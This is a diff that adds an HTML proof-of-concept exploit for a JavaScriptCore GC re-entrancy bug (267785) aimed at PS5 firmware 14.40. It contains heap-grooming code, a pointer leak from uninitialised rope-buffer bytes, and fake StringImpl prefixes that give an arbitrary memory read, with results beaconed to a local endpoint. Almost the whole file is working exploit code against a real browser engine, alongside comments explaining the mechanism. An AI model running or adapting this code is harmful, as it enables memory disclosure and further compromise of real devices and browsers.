@@ -1,0 +1,127 @@
+<!--
+  p998 - Bug 267785 (ErrorInstance::computeErrorInfo GC re-entrancy) as a
+  stable, repeatable primitive on PS5 14.40:
+    phase 1: prefix len=0  -> HIT leaks a JSC heap pointer from the 16
+             uninitialised tail bytes of a recycled 49-page rope buffer
+             (groom-filled with marker object pointers).
+    phase 2: prefix len=16 ptr=P -> next HIT reveals 16 bytes read from P
+             at the start of the confused frame name in error.stack.
+
+  See LEAK-TO-ARW.md in the repo root for the mechanism (fake StringImpl:
+  [4..7]=len, [8..15]=ptr, first 4 fiber chars = m_hashAndFlags;
+  first fiber byte must have bit 2 set: 'E'=0x45 works, 'A'=0x41 doesn't).
+
+  On BAD-P (tail 0x4545../0x6a6a../0x0) click again - the first recycled
+  block's tail is state dependent.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>p998 leak + arbitrary read (267785)</title></head>
+<body><pre id="log"></pre>
+<script>
+(function(){
+var L=document.getElementById('log');
+function emit(t,m){
+  var s=t+(m!==undefined?' '+m:''); L.textContent+=s+'\n';
+  try{var x=new XMLHttpRequest();x.open('GET','/beacon/P998-'+encodeURIComponent(s),false);x.send();}catch(e){}
+}
+window.onerror=function(m){emit('ERR',String(m).slice(0,140));};
+function q(name,def){
+  var m=new RegExp('[?&]'+name+'=([^&]*)').exec(location.search||'');
+  return m?decodeURIComponent(m[1]):def;
+}
+function hex(s){
+  var out='';
+  for(var i=0;i<s.length;i++){ var c=s.charCodeAt(i)&0xff; out+=(c<16?'0':'')+c.toString(16); }
+  return out;
+}
+function u32le(v){ return [v&255,(v>>>8)&255,(v>>>16)&255,(v>>>24)&255]; }
+function leHexToBig(h){ var out='0x'; for(var i=h.length-2;i>=0;i-=2) out+=h.substr(i,2); return BigInt(out); }
+function u64leBig(p){ var a=[]; for(var i=0;i<8;i++){ a.push(Number((p>>BigInt(8*i))&255n)); } return a; }
+function mkPrefix(len, ptrBig){
+  return String.fromCharCode.apply(null, u32le(1).concat(u32le(len>>>0)).concat(u64leBig(ptrBig)));
+}
+function hx(v){ return '0x'+v.toString(16); }
+
+var N=parseInt(q('n','196608'),10)||196608;
+var MAXITER=parseInt(q('maxiter','4000'),10)||4000;
+var G=parseInt(q('g','220'),10)||0;
+var AL=parseInt(q('al','25000'),10)||25000;
+var WAVES=parseInt(q('waves','24'),10)||0;
+var ROUNDS=parseInt(q('rounds','2'),10)||0;
+var ANCHOR=parseInt(q('anchor','98304'),10)||0;
+var SCRUB=parseInt(q('scrub','64'),10)||0;
+var JITTER=parseInt(q('jitter','393216'),10)||0;
+var FILL=q('fill','E')||'E';
+var READLEN=parseInt(q('readlen','16'),10)||16;
+
+var LO=BigInt('0x1000000000'), HI=BigInt('0x1008000000');
+function ptrLike(v){ return v>=LO && v<HI && (v&7n)===0n; }
+
+var prefix=mkPrefix(0,0n);
+emit('START','p998-v1 maxiter='+MAXITER+' n='+N+' readlen='+READLEN+' g='+G+' al='+AL+' waves='+WAVES+' rounds='+ROUNDS+' anchor='+ANCHOR+' scrub='+SCRUB+' jitter='+JITTER+' fill='+FILL);
+try{ Error.stackTraceLimit=2; }catch(e){ emit('LIMIT-ERR',String(e).slice(0,80)); }
+
+/* groom: 49-page slice butterflies filled with marker object pointers */
+window.__P998_MARKER={m:1};
+if(ANCHOR>0){ try{ window.__P998_ANCHOR='A'.repeat(ANCHOR); emit('ANCHOR','chars='+ANCHOR); }catch(e){ emit('ANCHOR-ERR',String(e).slice(0,60)); } }
+if(ROUNDS>0 && G>0){
+  try{
+    for(var r=0; r<ROUNDS; r++){
+      var keep=[];
+      var src=new Array(AL); src.fill(window.__P998_MARKER);
+      for(var gi=0; gi<G; gi++) keep.push(src.slice(0, AL));
+      src=null; keep=null;
+      for(var w=0; w<WAVES; w++){ var junk=[]; for(var j=0;j<20000;j++) junk.push({a:j,b:window.__P998_MARKER}); junk=null; }
+      emit('GROOM-ROUND','r='+(r+1)+'/'+ROUNDS);
+    }
+  }catch(e){ emit('GROOM-ERR',e.name+':'+String(e.message).slice(0,60)); }
+}
+
+window.__P998_PREFIX=prefix;
+window.__P998_FLAT='F'.repeat(64);
+var makeOuter=null;
+try{
+  makeOuter=new Function('return function () { arguments.callee.displayName = window.__P998_PREFIX + "'+FILL+'".repeat('+(N-16)+'); return (function () { arguments.callee.displayName = window.__P998_FLAT; return new Error(); })(); };');
+}catch(e){ emit('FN-ERR',String(e).slice(0,120)); return; }
+function scrub(n, v){ if (n<=0) return v; return scrub(n-1, v+1); }
+
+var phase=1, leakPtr=0n;
+var iter, outer, err, s, normal, h16, val, lastAt, nameStart;
+for(iter=0; iter<MAXITER; iter++){
+  outer=null; err=null; s='';
+  try{
+    outer=makeOuter();
+    err=outer();
+    if(SCRUB>0) scrub(SCRUB, 1);
+    if(JITTER>0){ var jr=(Math.imul(iter+1, 2654435761)>>>0)%JITTER; window.__P998_JUNK='j'.repeat(jr); }
+    s=err.stack||'';
+  }catch(e){ emit('ITER-ERR','iter='+iter+' '+String(e).slice(0,100)); break; }
+  normal=(s.indexOf(prefix)!==-1);
+  if(normal){ if((iter%20)===0) emit('PROGRESS','iter='+iter+' phase='+phase); continue; }
+
+  lastAt=s.lastIndexOf('@'); nameStart=lastAt-N;
+  h16=hex(s.slice(Math.max(0,lastAt-16),lastAt));
+  val=hex(s.slice(nameStart, nameStart+16));
+
+  if(phase===1){
+    emit('HIT1','iter='+iter+' w16='+h16+' len='+s.length);
+    var p=leHexToBig(h16.slice(8,24));   /* window bytes 4..11 = pointer P */
+    emit('LEAKPTR',hx(p));
+    if(!ptrLike(p)){ emit('BAD-P',hx(p)); break; }
+    leakPtr=p;
+    prefix=mkPrefix(READLEN, leakPtr);
+    window.__P998_PREFIX=prefix;
+    phase=2;
+    emit('PHASE2','prefix='+hex(prefix));
+    continue;
+  } else {
+    emit('HIT2','iter='+iter+' len='+s.length+' lastAt='+lastAt+' nameStart='+nameStart);
+    emit('READ-HEX',val);
+    emit('TAIL-HEX',h16);
+    emit('DONE','p998-read-done');
+    return;
+  }
+}
+emit('NOHIT','iter='+iter+' phase='+phase);
+emit('DONE','p998-nohit');
+})();
+</script></body></html>
